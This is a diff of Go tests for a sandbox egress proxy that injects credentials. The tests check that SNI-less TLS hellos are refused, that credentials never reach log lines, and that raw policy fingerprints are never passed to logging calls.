+	dialUpstreamFn = func(egresspolicy.Verdict, string, netip.AddrPort, int) (net.Conn, error) {
+		select {
+		case dialed <- struct{}{}:
+		default:
+		}
+		return nil, fmt.Errorf("must not dial")
+	}
+	t.Cleanup(func() { dialUpstreamFn = prevDial })
+
+	guestSide, proxySide := net.Pipe()
+	dst := netip.AddrPortFrom(netip.MustParseAddr("203.0.113.10"), 443)
+	done := make(chan struct{})
+	go func() {
+		defer close(done)
+		handleTLS(proxySide, ent, dst)
+	}()
+
+	// ServerName "" and no SNI extension at all: crypto/tls omits server_name
+	// when ServerName is empty, which is the case ParseSNI reports as a
+	// SUCCESSFUL parse with an empty result.
+	//
+	// The handshake runs in a goroutine because handleTLS does not close the
+	// connection on this path — handleProxyConn's defer does that in
+	// production — so a synchronous Handshake would wait for a ServerHello
+	// that is never coming.
+	tc := tls.Client(guestSide, &tls.Config{InsecureSkipVerify: true, MinVersion: tls.VersionTLS12})
+	hs := make(chan error, 1)
+	go func() { hs <- tc.Handshake() }()
+
+	select {
+	case <-done:
+	case <-time.After(5 * time.Second):
+		t.Fatalf("handleTLS did not return — an armed sandbox's SNI-less hello must be refused, not served")
+	}
+	_ = guestSide.Close()
+	select {
+	case err := <-hs:
+		if err == nil {
+			t.Fatalf("the guest completed a TLS handshake for an SNI-less hello on an armed sandbox")
+		}
+	case <-time.After(5 * time.Second):
+		t.Fatalf("the guest's handshake neither completed nor failed after the proxy refused")
+	}
+	select {
+	case <-dialed:
+		t.Fatalf("the proxy dialed upstream for an SNI-less hello on an armed sandbox")
+	default:
+	}
+}
+
+// ── log hygiene ─────────────────────────────────────────────────────────────
+
+// TestCredentialNeverReachesALogLine is the source-of-truth test for design
+// v2 §8: no value, and no placeholder→value mapping, in ANY log line. It drives
+// a full armed exchange plus a refusal with the per-connection verbose logging
+// turned ON, which is the loudest the proxy ever gets.
+func TestCredentialNeverReachesALogLine(t *testing.T) {
+	var buf bytes.Buffer
+	var mu sync.Mutex
+	prevOut, prevFlags := log.Writer(), log.Flags()
+	log.SetOutput(&lockedWriter{mu: &mu, w: &buf})
+	log.SetFlags(0)
+	prevVerbose := proxyVerbose
+	proxyVerbose = true
+	t.Cleanup(func() {
+		log.SetOutput(prevOut)
+		log.SetFlags(prevFlags)
+		proxyVerbose = prevVerbose
+	})
+
+	ph := secPlaceholder("logs")
+	ent := secArmedSandbox(t, "sbx_logs", "10.42.7.20",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred}, nil, nil)
+
+	// 1. A successful substituting request whose response echoes the credential
+	//    in a header AND a body.
+	origin := echoOrigin(t, func(*http.Request) string {
+		return "X-Echo: " + secCred + "\r\n"
+	}, "body "+secCred)
+	rig := startArmedRig(t, ent, secHostA, origin, egresspolicy.VerdictAllowByDomain)
+	req := rig.send(t, http.MethodGet, "/", secHostA, nil)
+	_ = readBody(t, rig.read(t, req))
+
+	// 2. A refused response shape.
+	origin2 := newSecOrigin(t, func(_ int, _ *http.Request, _ *bufio.Reader, c net.Conn) bool {
+		_, _ = io.WriteString(c, "HTTP/1.1 206 Partial Content\r\nContent-Length: 0\r\n\r\n")
+		return true
+	})
+	rig2 := startArmedRig(t, ent, secHostA, origin2, egresspolicy.VerdictAllowByDomain)
+	req2 := rig2.send(t, http.MethodGet, "/", secHostA, nil)
+	_ = readBody(t, rig2.read(t, req2))
+
+	// 3. A health-gate refusal.
+	l2Mu.Lock()
+	antispoofInstalled = false
+	l2Mu.Unlock()
+	rig3 := startArmedRig(t, ent, secHostA, origin, egresspolicy.VerdictAllowByDomain)
+	req3 := rig3.send(t, http.MethodGet, "/", secHostA, nil)
+	_ = readBody(t, rig3.read(t, req3))
+
+	// 4. A policy fingerprint, which embeds header VALUES verbatim. The hash is
+	//    the only form that may ever be written down.
+	log.Printf("[test] policy=%s", ent.policy.FingerprintHash())
+
+	mu.Lock()
+	logged := buf.String()
+	mu.Unlock()
+	if logged == "" {
+		t.Fatalf("nothing was logged at all — this test would pass vacuously")
+	}
+	if strings.Contains(logged, secCred) {
+		for _, line := range strings.Split(logged, "\n") {
+			if strings.Contains(line, secCred) {
+				t.Errorf("a log line carries the credential: %q", line)
+			}
+		}
+		t.FailNow()
+	}
+	// The placeholder alone is documented as safe, but a line carrying BOTH is
+	// the mapping, which is not.
+	for _, line := range strings.Split(logged, "\n") {
+		if strings.Contains(line, ph) && strings.Contains(line, secCred) {
+			t.Fatalf("a log line carries the placeholder→value mapping: %q", line)
+		}
+	}
+}
+
+type lockedWriter struct {
+	mu *sync.Mutex
+	w  io.Writer
+}
+
+func (l *lockedWriter) Write(p []byte) (int, error) {
+	l.mu.Lock()
+	defer l.mu.Unlock()
+	return l.w.Write(p)
+}
+
+// ── the recording origin ────────────────────────────────────────────────────
+
+// secOrigin is a fake upstream that speaks RAW bytes and remembers the header
+// block of the last request it read. Raw rather than an httptest.Server
+// because half these tests need message shapes net/http will not put on the
+// wire on demand (a bare 206, a 1xx, a lying Content-Length), and the header
+// record is what lets an assertion be about bytes that were on a socket rather
+// than about a branch the proxy took.
+type secOrigin struct {
+	addr    string
+	mu      sync.Mutex
+	seen    []string
+	conns   int
+	lastHdr http.Header
+}
+
+func newSecOrigin(t *testing.T, reply func(n int, req *http.Request, br *bufio.Reader, c net.Conn) bool) *secOrigin {
+	t.Helper()
+	ln, err := net.Listen("tcp", "127.0.0.1:0")
+	if err != nil {
+		t.Fatalf("listen: %v", err)
+	}
+	t.Cleanup(func() { _ = ln.Close() })
+	o := &secOrigin{addr: ln.Addr().String()}
+	go func() {
+		for {
+			c, err := ln.Accept()
+			if err != nil {
+				return
+			}
+			o.mu.Lock()
+			o.conns++
+			o.mu.Unlock()
+			go func() {
+				defer c.Close()
+				_ = c.SetDeadline(time.Now().Add(30 * time.Second))
+				br := bufio.NewReader(c)
+				for n := 0; ; n++ {
+					req, err := http.ReadRequest(br)
+					if err != nil {
+						return
+					}
+					o.mu.Lock()
+					o.seen = append(o.seen, req.Method+" "+req.URL.Path)
+					o.lastHdr = req.Header.Clone()
+					o.mu.Unlock()
+					// Drain so the next request starts at a message boundary.
+					_, _ = io.Copy(io.Discard, req.Body)
+					if !reply(n, req, br, c) {
+						return
+					}
+				}
+			}()
+		}
+	}()
+	return o
+}
+
+func (o *secOrigin) requests() []string {
+	o.mu.Lock()
+	defer o.mu.Unlock()
+	return append([]string(nil), o.seen...)
+}
+
+func (o *secOrigin) connections() int {
+	o.mu.Lock()
+	defer o.mu.Unlock()
+	return o.conns
+}
+
+func (o *secOrigin) lastAuth() string { return o.lastHeader(secAuthHeader) }
+
+// lastHeader returns one header of the most recent request the origin read.
+func (o *secOrigin) lastHeader(name string) string {
+	o.mu.Lock()
+	defer o.mu.Unlock()
+	if o.lastHdr == nil {
+		return ""
+	}
+	return o.lastHdr.Get(textproto.CanonicalMIMEHeaderKey(name))
+}
+
+// ── source fence ────────────────────────────────────────────────────────────
+
+// TestPolicyFingerprintIsNeverLogged is a source fence, not a behaviour test.
+//
+// Policy.Fingerprint() embeds every transform header VALUE verbatim
+// (policy.go). Under org-secrets those values carry the placeholder rather than
+// the credential, so the raw string is not a disclosure TODAY — but a
+// fingerprint is exactly the kind of opaque-looking blob that gets dropped into
+// a log line years later by someone who never read that comment, and by then
+// the value in it may be something else. FingerprintHash() compares identically
+// for the only thing a fingerprint is for.
+//
+// Checked over the source because there is no runtime moment at which "this
+// string was never logged anywhere" can be observed.
+func TestPolicyFingerprintIsNeverLogged(t *testing.T) {
+	files, err := filepath.Glob("*.go")
+	if err != nil {
+		t.Fatalf("glob: %v", err)
+	}
+	if len(files) == 0 {
+		t.Fatalf("no sources found — this fence would pass vacuously")
+	}
+	// Anything that takes a format string or writes somewhere.
+	sinks := []string{"log.", "fmt.Print", "fmt.Fprint", "fmt.Sprint", "fmt.Errorf",
+		"errors.New", "sentry", "Sentry", "secretLog", "proxyLog"}
+	scanned := 0
+	for _, f := range files {
+		if strings.HasSuffix(f, "_test.go") {
+			continue
+		}
+		src, err := os.ReadFile(f)
+		if err != nil {
+			t.Fatalf("read %s: %v", f, err)
+		}
+		scanned++
+		for i, line := range strings.Split(string(src), "\n") {
+			code := line
+			if k := strings.Index(code, "//"); k >= 0 {
+				code = code[:k]
+			}
+			if !strings.Contains(code, ".Fingerprint()") {
+				continue
+			}
+			for _, sink := range sinks {
+				if strings.Contains(code, sink) {
+					t.Errorf("%s:%d passes the raw policy fingerprint to %s — use FingerprintHash():\n\t%s",
+						f, i+1, sink, strings.TrimSpace(line))
+				}
+			}
+		}
+	}
+	if scanned == 0 {
+		t.Fatalf("no non-test sources scanned")
+	}
+}
